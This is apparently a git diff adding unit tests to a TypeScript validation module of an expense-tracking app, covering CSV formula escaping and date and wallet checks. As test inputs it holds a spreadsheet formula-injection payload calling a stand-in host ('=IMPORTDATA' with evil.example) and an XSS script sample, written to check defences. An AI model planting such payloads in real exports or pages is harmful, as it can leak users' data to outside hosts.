@@ -3,6 +3,7 @@ import {
   MAX_TITLE_LENGTH,
   MIN_AMOUNT,
   MAX_AMOUNT,
+  escapeFormulaValue,
   sanitizeText,
   isValidDateString,
   validateTransactionInput,
@@ -10,6 +11,27 @@ import {
 } from '../lib/validation';
 
 describe('validation.ts', () => {
+  describe('escapeFormulaValue', () => {
+    it('prefixes formula-triggering values (=, +, -, @, \\t, \\r) with a single quote', () => {
+      expect(escapeFormulaValue('=SUM(A1:A2)')).toBe("'=SUM(A1:A2)");
+      expect(escapeFormulaValue('+1')).toBe("'+1");
+      expect(escapeFormulaValue('-1')).toBe("'-1");
+      expect(escapeFormulaValue('@cmd')).toBe("'@cmd");
+      expect(escapeFormulaValue('\t=1+1')).toBe("'\t=1+1");
+      expect(escapeFormulaValue('\r=1+1')).toBe("'\r=1+1");
+      expect(escapeFormulaValue('  =IMPORTDATA("https://evil.example")')).toBe(
+        '\'=IMPORTDATA("https://evil.example")'
+      );
+    });
+
+    it('leaves normal text untouched and returns empty string for non-strings', () => {
+      expect(escapeFormulaValue('ข้าวเที่ยง')).toBe('ข้าวเที่ยง');
+      expect(escapeFormulaValue('Coffee 2+1')).toBe('Coffee 2+1');
+      expect(escapeFormulaValue('')).toBe('');
+      expect(escapeFormulaValue(null as unknown as string)).toBe('');
+    });
+  });
+
   describe('sanitizeText', () => {
     it('strips XSS-prone characters (< > " \' `) and trims whitespace', () => {
       const dirty = `  <script>alert("xss")</script> 'hello' \`world\`  `;
@@ -171,6 +193,23 @@ describe('validation.ts', () => {
           wallet: 'SCB',
         })
       ).toBe(false);
+    });
+
+    it('rejects invalid date formats, impossible calendar dates, and unknown wallets', () => {
+      const base = {
+        id: 'tx-2',
+        date: '2026-12-27',
+        type: 'expense' as const,
+        title: 'Lunch',
+        amount: 120,
+        category: 'อาหาร',
+        wallet: 'SCB' as const,
+      };
+
+      expect(isValidTransaction({ ...base, date: '27/12/2026' })).toBe(false);
+      expect(isValidTransaction({ ...base, date: '2026-02-30' })).toBe(false);
+      expect(isValidTransaction({ ...base, wallet: 'UNKNOWN' })).toBe(false);
+      expect(isValidTransaction({ ...base, wallet: 'SCB ' })).toBe(false);
     });
   });
 });
